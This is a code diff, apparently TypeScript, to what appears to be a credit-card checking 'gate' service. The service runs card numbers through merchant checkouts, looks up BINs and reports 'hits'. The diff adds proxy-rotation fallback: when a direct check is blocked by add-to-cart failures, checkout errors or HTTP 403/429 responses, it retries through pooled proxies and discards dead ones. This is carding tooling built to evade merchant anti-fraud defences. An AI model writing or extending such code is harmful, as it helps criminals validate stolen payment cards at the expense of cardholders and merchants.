@@ -8,6 +8,8 @@ import type { GateResponseRepository } from "@/repositories/gate-response.reposi
 import type { GateInfo } from "@/models/gate";
 import type { BinLookup } from "@/integrations/bin-lookup";
 import type { HitNotifier } from "@/integrations/hit-notifier";
+import type { FallbackProxyPool } from "@/integrations/fallback-proxy";
+import type { ParsedProxy } from "@/models/proxy";
 
 export type GateService = {
   readonly check: (identifier: string, cc: string, proxy?: string) => Promise<GateResponse>;
@@ -17,6 +19,7 @@ export type GateService = {
 
 const transientAttempts = 3;
 const transientDelayMs = 350;
+const fallbackAttempts = 4;
 
 function isTransient(response: string): boolean {
   const normalized = response.toUpperCase();
@@ -34,6 +37,31 @@ function isTransient(response: string): boolean {
   );
 }
 
+function isBlockedDirect(response: string): boolean {
+  const normalized = response.toUpperCase();
+  return (
+    normalized.includes("SESSION LOOKUP FAILED") ||
+    normalized.includes("ADD TO CART FAILED") ||
+    normalized.includes("CHECKOUT UNAVAILABLE") ||
+    normalized.includes("CHECKOUT PAGE UNAVAILABLE") ||
+    normalized.includes("SITE_UNREACHABLE") ||
+    normalized.includes("(403)") ||
+    normalized.includes("(429)")
+  );
+}
+
+function isProxyError(response: string): boolean {
+  const normalized = response.toUpperCase();
+  return (
+    normalized.includes("PROXY AUTHENTICATION REQUIRED") ||
+    normalized.includes("PROXY REJECTED") ||
+    normalized.includes("FAILED TO CONNECT") ||
+    normalized.includes("REQUEST TIMEOUT") ||
+    normalized.includes("PROXY DEAD") ||
+    normalized.includes("PROXY_ERROR")
+  );
+}
+
 function sleep(milliseconds: number): Promise<void> {
   return new Promise((resolve) => setTimeout(resolve, milliseconds));
 }
@@ -43,6 +71,7 @@ export function createGateService(
   responseRepository: GateResponseRepository,
   bins: BinLookup,
   hits: HitNotifier,
+  fallbackPool?: FallbackProxyPool,
 ): GateService {
   return {
     async check(identifier, cc, proxy) {
@@ -79,14 +108,16 @@ export function createGateService(
         responseRepository.append(gateName, response);
         return response;
       }
+      const selectedProxy: ParsedProxy | undefined = proxyResult?.ok ? proxyResult.proxy : undefined;
+      const proxyUrl = selectedProxy?.url ?? proxy;
 
       const binPromise = bins.find(cardResult.card.number.slice(0, 6));
 
       let result = await gate.check({
         cc,
         card: cardResult.card,
-        proxy,
-        parsedProxy: proxyResult?.ok ? proxyResult.proxy : undefined,
+        proxy: proxyUrl,
+        parsedProxy: selectedProxy,
         fetch,
       });
       for (
@@ -98,10 +129,37 @@ export function createGateService(
         result = await gate.check({
           cc,
           card: cardResult.card,
-          proxy,
-          parsedProxy: proxyResult?.ok ? proxyResult.proxy : undefined,
+          proxy: proxyUrl,
+          parsedProxy: selectedProxy,
           fetch,
         });
+      }
+
+      let activeProxy: ParsedProxy | undefined = selectedProxy;
+      if (
+        result.status === "error" &&
+        isBlockedDirect(result.response) &&
+        selectedProxy === undefined &&
+        fallbackPool !== undefined
+      ) {
+        for (let attempt = 0; attempt < fallbackAttempts; attempt += 1) {
+          const fallback = await fallbackPool.pick();
+          if (!fallback) break;
+          const fallbackResult = await gate.check({
+            cc,
+            card: cardResult.card,
+            proxy: fallback.url,
+            parsedProxy: fallback,
+            fetch,
+          });
+          if (isProxyError(fallbackResult.response)) {
+            fallbackPool.markFailed(fallback);
+            continue;
+          }
+          result = fallbackResult;
+          activeProxy = fallback;
+          break;
+        }
       }
       const timetaken = formatTimetaken(performance.now() - startedAt);
       const bin = await binPromise;
@@ -110,7 +168,7 @@ export function createGateService(
         cc,
         response: result.response,
         status: result.status,
-        ip: proxyResult?.ok ? proxyResult.proxy.hostPort : "direct",
+        ip: activeProxy?.hostPort ?? "direct",
         timetaken,
         bin,
       };
